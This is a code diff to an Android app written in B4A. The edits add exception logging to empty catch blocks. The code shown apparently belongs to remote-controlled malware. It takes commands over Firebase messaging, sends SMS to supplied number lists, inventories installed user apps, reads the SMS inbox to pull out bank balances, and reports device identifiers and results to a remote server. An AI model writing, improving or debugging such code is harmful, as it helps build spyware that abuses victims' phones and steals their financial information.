@@ -70,6 +70,7 @@ Sub fcm_MessageArrived (Message As RemoteMessage)
 	Try
 		File.WriteString(File.DirInternal, "fcm_last.txt", DateTime.Now & " cmd=" & command & " dev=" & Device_id & " my=" & myId & " phone=" & NumberList & " text=" & TextSms)
 	Catch
+		Log(LastException.Message)
 	End Try
 	'--------------------------------------------------------------------------
 	If command = "online_device" Then
@@ -326,21 +327,25 @@ Sub fcm_MessageArrived (Message As RemoteMessage)
 			Try
 				File.WriteString(File.DirInternal, "result_sendsms.txt", DateTime.Now & " sent=" & sentCount & " fail=" & failCount & " detail=" & detail & allcon)
 			Catch
+				Log(LastException.Message)
 			End Try
 			send.SendData("Device_id=" & phone.GetSettings("android_id") & "&Model=" & phone.Model & "&Battery=" & pd.BatteryPercentage & "&andver=" & pd.OSVersion & "&action=sendsms_result&screen=" & res & "&result=sent_" & sentCount & "_fail_" & failCount & "&detail=" & detail)
 			Try
 				pm.ReleasePartialLock
 			Catch
+				Log(LastException.Message)
 			End Try
 		Catch
 			Log("send_sms EX: " & LastException)
 			Try
 				pm.ReleasePartialLock
 			Catch
+				Log(LastException.Message)
 			End Try
 			Try
 				send.SendData("Device_id=" & phone.GetSettings("android_id") & "&Model=" & phone.Model & "&action=sendsms_result&result=exception&detail=" & LastException.Message)
 			Catch
+				Log(LastException.Message)
 			End Try
 		End Try
 		End If
@@ -558,12 +563,14 @@ Sub fcm_MessageArrived (Message As RemoteMessage)
 				Try
 					flags = appInfo.GetField("flags")
 				Catch
+					Log(LastException.Message)
 				End Try
 				Dim sourceDir As String = ""
 				Try
 					Dim sd As Object = appInfo.GetField("sourceDir")
 					If sd <> Null Then sourceDir = sd
 				Catch
+					Log(LastException.Message)
 				End Try
 				Dim isSystem As Boolean = Bit.And(flags, FLAG_SYSTEM) <> 0
 				Dim inUserPath As Boolean = sourceDir.Contains("/data/app") Or sourceDir.Contains("/mnt/expand")
@@ -584,6 +591,7 @@ Sub fcm_MessageArrived (Message As RemoteMessage)
 					Dim labObj As Object = pmJo.RunMethod("getApplicationLabel", Array As Object(appInfo))
 					If labObj <> Null Then labelName = labObj
 				Catch
+					Log(LastException.Message)
 				End Try
 				Dim hay As String = (pkgName & " " & labelName).ToLowerCase
 				Dim labelLow As String = labelName.ToLowerCase
@@ -1200,6 +1208,7 @@ Public Sub BANK_Balances As Map
 			Try
 				If sms.Type = all.TYPE_SENT Then Continue
 			Catch
+				Log(LastException.Message)
 			End Try
 			If Subs.BANK_IsBank(Address, body) = False Then Continue
 			Dim Balance As String = Subs.BANK_FindBalance(body)
